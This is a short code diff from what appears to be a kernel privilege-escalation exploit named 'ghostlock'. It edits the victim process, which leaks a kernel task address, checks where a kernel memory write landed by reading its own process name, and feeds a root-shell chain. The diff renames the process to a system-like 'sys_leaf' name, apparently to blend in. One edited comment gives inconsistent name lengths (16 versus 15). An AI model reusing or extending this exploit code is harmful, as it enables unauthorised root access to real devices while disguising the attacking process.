@@ -30,7 +30,7 @@ namespace ghostlock::session::victim {
         setpgid(0, 0); /* own group; the parent kills the whole tree on timeout */
         fcntl(p.uid_write.get(), F_SETFD, FD_CLOEXEC); /* keep the probe pipe out of the
                                           * root shell / ksud chain */
-        prctl(PR_SET_NAME, "ghostleaf_0123456789");
+        prctl(PR_SET_NAME, "sys_leaf_0123456");
         /* a real leak reproduces, a fluke vote winner does not. w2 writes to
      * this address, so two runs must agree or the leak is discarded. */
         uintptr_t my_task = attack::perf_find_task();
@@ -85,8 +85,8 @@ namespace ghostlock::session::victim {
                 write(p.uid_write.get(), &code, sizeof(code));
             } else if (cmd == 'M') {
                 /* Report comm length + first byte to tell which side a leaf=1 write
-             * landed: comm "ghostleaf_012345" zeroed at [target] reads len 0, at
-             * [target+8] len 8, untouched len 15. */
+             * landed: comm "sys_leaf_012345" zeroed at [target] reads len 0, at
+             * [target+8] len 8, untouched len 16 (PR_SET_NAME keeps 15). */
                 std::array < char, 24 > comm{};
                 support::UniqueFd cf(open("/proc/self/comm", O_RDONLY | O_CLOEXEC));
                 if (cf.valid()) {
